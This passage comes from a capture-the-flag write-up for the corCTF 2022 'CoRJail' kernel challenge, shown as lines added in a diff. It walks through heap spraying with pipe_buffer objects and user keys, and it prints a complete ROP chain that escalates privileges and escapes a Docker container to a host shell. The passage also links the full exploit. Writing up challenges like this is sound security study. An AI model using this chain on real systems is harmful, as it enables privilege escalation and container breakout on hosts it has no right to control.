+In other words, since the chunk used by `setxattr` is automatically freed when the function returns, we allocate a user key (remember, the first member of a `user_key_payload` structure is not initialized) to prevent the first QWORD we just set with *setxattr* from being overwritten by a subsequent allocation. [[5]](#hl-9-17)
+
+Doing so, we will overwrite the `next` field of the `poll_list` structure in kmalloc-32 with the `target - 0x18` bytes. **[Fig. 4B]**
+
+![](https://syst3mfailure.io/assets/images/4.png)
+
+Originally, my goal was to arbitrarily free a `tty_struct` and get RIP control overwriting its [tty_operations](https://elixir.bootlin.com/linux/v5.10.127/source/include/linux/tty_driver.h#L246) pointer. Then I changed my mind (too many checks, even if they can be bypassed), and I decided to target a [pipe_buffer](https://elixir.bootlin.com/linux/v5.10.127/source/include/linux/pipe_fs_i.h#L26) structure.
+
+``` c
+[...]
+
+for (int i = 0; i < 72; i++)
+    free_tty(i); // [1]
+
+sleep(1); // GC TTYs
+
+for (int i = 0; i < 1024; i++)
+    alloc_pipe_buff(i); // [2]
+
+[...]
+
+free_all_keys(false);
+
+for (int i = 0; i < 31; i++)
+    keys[i] = alloc_key(n_keys++, buff, 600); // [3]
+
+for (int i = 0; i < 1024; i++)
+    release_pipe_buff(i); // [4]
+
+[...]
+```
+
+We proceed freeing all TTYs [[1]](#hl-10-4), and we spray `pipe_buffer` objects [[2]](#hl-10-9). This way we replace all `tty_struct` with `pipe_buffer` in kmalloc-1024. Then, we wait until timers expire, and the `pipe_buffer` object pointed by the `next` field of the corrupted `poll_list`, is automatically freed. **[Fig. 5.A]**
+
+Finally, we free all user keys, and we reallocate them in kmalloc-1024: we use them to spray our ROP-chain. [[3]](#hl-10-16) One of the key payloads will corrupt the target `pipe_buffer`, overwriting the [anon_pipe_buf_ops](https://elixir.bootlin.com/linux/v5.10.127/source/fs/pipe.c#L213) pointer with a stack pivot gadget.
+
+Now we only need to close all pipes, triggering the call to [pipe_release()](https://elixir.bootlin.com/linux/v5.10.127/source/fs/pipe.c#L714). [[4]](#hl-10-19) This, will execute our stack pivot gadget and we will be finally able to hijack control flow. **[Fig. 5B]**
+
+![](https://syst3mfailure.io/assets/images/5.png)
+
+## The Exploit - Container Escape
+
+The last piece of the puzzle is the ROP-chain to use to escape from the container. Let’s take a look to what I used in the exploit:
+
+``` c
+buff = (char *)calloc(1, 1024);
+
+// Stack pivot    [1]
+*(uint64_t *)&buff[0x10] = target_object + 0x30;             // anon_pipe_buf_ops
+*(uint64_t *)&buff[0x38] = kernel_base + 0xffffffff81882840; // push rsi ; in eax, dx ; jmp qword ptr [rsi + 0x66]
+*(uint64_t *)&buff[0x66] = kernel_base + 0xffffffff810007a9; // pop rsp ; ret
+*(uint64_t *)&buff[0x00] = kernel_base + 0xffffffff813c6b78; // add rsp, 0x78 ; ret
+
+// ROP
+rop = (uint64_t *)&buff[0x80];
+
+// creds = prepare_kernel_cred(0)   [2]
+*rop ++= kernel_base + 0xffffffff81001618; // pop rdi ; ret
+*rop ++= 0;                                // 0
+*rop ++= kernel_base + 0xffffffff810ebc90; // prepare_kernel_cred
+
+// commit_creds(creds)    [3]
+*rop ++= kernel_base + 0xffffffff8101f5fc; // pop rcx ; ret
+*rop ++= 0;                                // 0
+*rop ++= kernel_base + 0xffffffff81a05e4b; // mov rdi, rax ; rep movsq qword ptr [rdi], qword ptr [rsi] ; ret
+*rop ++= kernel_base + 0xffffffff810eba40; // commit_creds
+
+// task = find_task_by_vpid(1)    [4]
+*rop ++= kernel_base + 0xffffffff81001618; // pop rdi ; ret
+*rop ++= 1;                                // pid
+*rop ++= kernel_base + 0xffffffff810e4fc0; // find_task_by_vpid
+
+// switch_task_namespaces(task, init_nsproxy)    [5]
+*rop ++= kernel_base + 0xffffffff8101f5fc; // pop rcx ; ret
+*rop ++= 0;                                // 0
+*rop ++= kernel_base + 0xffffffff81a05e4b; // mov rdi, rax ; rep movsq qword ptr [rdi], qword ptr [rsi] ; ret
+*rop ++= kernel_base + 0xffffffff8100051c; // pop rsi ; ret
+*rop ++= kernel_base + 0xffffffff8245a720; // init_nsproxy;
+*rop ++= kernel_base + 0xffffffff810ea4e0; // switch_task_namespaces
+
+// new_fs = copy_fs_struct(init_fs)    [6]
+*rop ++= kernel_base + 0xffffffff81001618; // pop rdi ; ret
+*rop ++= kernel_base + 0xffffffff82589740; // init_fs;
+*rop ++= kernel_base + 0xffffffff812e7350; // copy_fs_struct;
+*rop ++= kernel_base + 0xffffffff810e6cb7; // push rax ; pop rbx ; ret
+
+// current = find_task_by_vpid(getpid())    [7]
+*rop ++= kernel_base + 0xffffffff81001618; // pop rdi ; ret
+*rop ++= getpid();                         // pid
+*rop ++= kernel_base + 0xffffffff810e4fc0; // find_task_by_vpid
+
+// current->fs = new_fs    [8]
+*rop ++= kernel_base + 0xffffffff8101f5fc; // pop rcx ; ret
+*rop ++= 0x6e0;                            // current->fs
+*rop ++= kernel_base + 0xffffffff8102396f; // add rax, rcx ; ret
+*rop ++= kernel_base + 0xffffffff817e1d6d; // mov qword ptr [rax], rbx ; pop rbx ; ret
+*rop ++= 0;                                // rbx
+
+// kpti trampoline    [9]
+*rop ++= kernel_base + 0xffffffff81c00ef0 + 22; // swapgs_restore_regs_and_return_to_usermode + 22
+*rop ++= 0;
+*rop ++= 0;
+*rop ++= (uint64_t)&win;
+*rop ++= usr_cs;
+*rop ++= usr_rflags;
+*rop ++= (uint64_t)(stack + 0x5000);
+*rop ++= usr_ss;
+```
+
+The first part has nothing special. We use a stack pivot gadget to hijack control flow [[1]](#hl-11-3), then [prepare_kernel_cred()](https://elixir.bootlin.com/linux/v5.10.127/source/kernel/cred.c#L682) [[2]](#hl-11-12) and [commit_creds()](https://elixir.bootlin.com/linux/v5.10.127/source/kernel/cred.c#L437) [[3]](#hl-11-17) to escalate privileges, and then we locate the Docker container task using [find_task_by_vpid()](https://elixir.bootlin.com/linux/v5.10.127/source/kernel/pid.c#L420) [[4]](#hl-11-23) and we use [switch_task_namespaces()](https://elixir.bootlin.com/linux/v5.10.127/source/kernel/nsproxy.c#L242) [[5]](#hl-11-28) to replace its nsproxy structure with [init_nsproxy](https://elixir.bootlin.com/linux/v5.10.127/source/kernel/nsproxy.c#L32). But this is not enough to escape from the container.
+
+In Docker containers, unlike Google’s kCTF, [setns()](https://linux.die.net/man/2/setns) is blocked by default by seccomp, this means that we cannot use it to enter other namespaces after returning in user-space. We need to find an alternative approach, and we need to implement it in the ROP-chain.
+
+Reading the [setns()](https://elixir.bootlin.com/linux/v5.10.127/source/kernel/nsproxy.c#L532) source code, we can see that it calls [commit_nsset()](https://elixir.bootlin.com/linux/v5.10.127/source/kernel/nsproxy.c#L498) to actually move the task into a different namespace. We can replicate what it does using [copy_fs_struct()](https://elixir.bootlin.com/linux/v5.10.127/source/fs/fs_struct.c#L112) to clone the [init_fs](https://elixir.bootlin.com/linux/v5.10.127/source/fs/fs_struct.c#L163) structure [[6]](#hl-11-36), then we locate the current task using `find_task_by_vpid()` [[7]](#hl-11-42) and we manually install the new [fs_struct](https://elixir.bootlin.com/linux/v5.10.127/source/include/linux/fs_struct.h#L9) using a write-what-where gadget. [[8]](#hl-11-47)
+
+We can finally use the KPTI trampoline with `swapgs_restore_regs_and_return_to_usermode` and get a shell on the host. [[9]](#hl-11-54)
+
+Here is the final exploit in action:
+
+![](https://syst3mfailure.io/assets/images/exploit.gif)
+
+The final exploit can be found here: [exploit.c](https://syst3mfailure.io/assets/files/exploit.c).
+
+PS: In the exploit I assign the process to another core before creating poll threads. This is useful to reduce noise due to thread creation on core 0 slabs. Once a thread has been created, it is assigned back to core-0 before calling `poll()`.
+
+## Conclusion
+
+`poll_list` objects, can be used to obtain an arbitrary free primitive in almost every general purpose cache. Many recent vulnerabilities can be exploited using this structure in complete absence of `msg_msg` objects.
+
+CoRJail only had one solver. A big shout out goes to [Kylebot](https://kylebot.net) for getting first blood. It turns out that [Extended security attributes](https://www.man7.org/linux/man-pages/man7/xattr.7.html) were usable inside the container without requiring any special capability. So he could solve the challenge transforming the Off-By-Null in kmalloc-4k into a Cross-Cache Null Byte Overflow, targeting the `list.next` pointer of a [simple_xattr](https://elixir.bootlin.com/linux/v5.10.127/source/include/linux/xattr.h#L77) structure in kmalloc-192.
+
+This cache is unaligned, so he made the corrupted pointer point in middle of another `simple_xattr` object in the same slab. Here, he forged a fake header to obtain an Out-Of-Bounds Read primitive.
+
+To fake a `simple_xattr` structure, he needed a valid pointer containing controlled data in the `name` field, so he ended up using another kCTF technique. He faked the pointer and its content using cpu_entry_area. This memory region is not affected by KASLR, and as reported by Kylebot, it is possible to use a div 0 or a ud2 instruction to copy all CPU registers in this zone and use them as a payload.
+
+After obtaining information leak, he used the recent [unlinking attack with simple_xattr](https://www.starlabs.sg/blog/2022/06-io_uring-new-code-new-bugs-and-a-new-exploit-technique/#unlinking-attack) to overwrite the [file_operations](https://elixir.bootlin.com/linux/v5.10.127/source/include/linux/fs.h#L1822) pointer of a [file](https://elixir.bootlin.com/linux/v5.10.127/source/include/linux/fs.h#L916) structure with a controlled heap address. From here he could hijack control flow and use a ROP-chain to escape from the container. What a crazy approach! Isn’t it?
+
+If you have any question or need any clarification, feel free to contact me. You can find my contact information in [About](https://syst3mfailure.io/about).
+
+The challenge can be downloaded from the [corCTF 2022 Public Archive](https://github.com/Crusaders-of-Rust/corCTF-2022-public-challenge-archive/tree/master/pwn/corjail).
+
+## References
+
+*Syscall statistics patch*
+
+- <https://lwn.net/Articles/896474/>
+
+*Utilizing msg_msg Objects For Arbitrary Read And Arbitrary Write In The Linux Kernel*
+
+- <https://www.willsroot.io/2021/08/corctf-2021-fire-of-salvation-writeup.html> (Part 1: Fire Of Salvation)
+- <https://syst3mfailure.io/wall-of-perdition> (Part 2: Wall Of Perdition)
+
+*modprobe_path trick*
+
+- <https://github.com/smallkirby/kernelpwn/blob/master/technique/modprobe_path.md>
+
+*Unlinking attack with simple_xattr*
+
+- <https://www.starlabs.sg/blog/2022/06-io_uring-new-code-new-bugs-and-a-new-exploit-technique/#unlinking-attack>
